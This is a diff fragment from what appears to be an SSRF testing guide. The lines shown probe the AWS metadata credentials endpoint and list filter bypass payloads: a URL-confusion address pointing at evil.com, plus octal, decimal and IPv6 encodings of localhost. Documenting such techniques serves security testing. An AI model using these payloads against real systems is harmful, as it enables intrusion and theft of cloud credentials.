@@ -205,7 +205,7 @@ Step 3: Test cloud metadata services (AWS example)
   http://169.254.169.254/latest/meta-data/iam/security-credentials/
 
 Step 4: SSRF filter bypass techniques
-  http://<EMAIL-REDACTED>     # URL confusion
+  http://127.0.0.1@evil.com     # URL confusion
   http://0177.0.0.1/            # Octal encoding
   http://2130706433/            # Decimal encoding
   http://[::1]/                 # IPv6
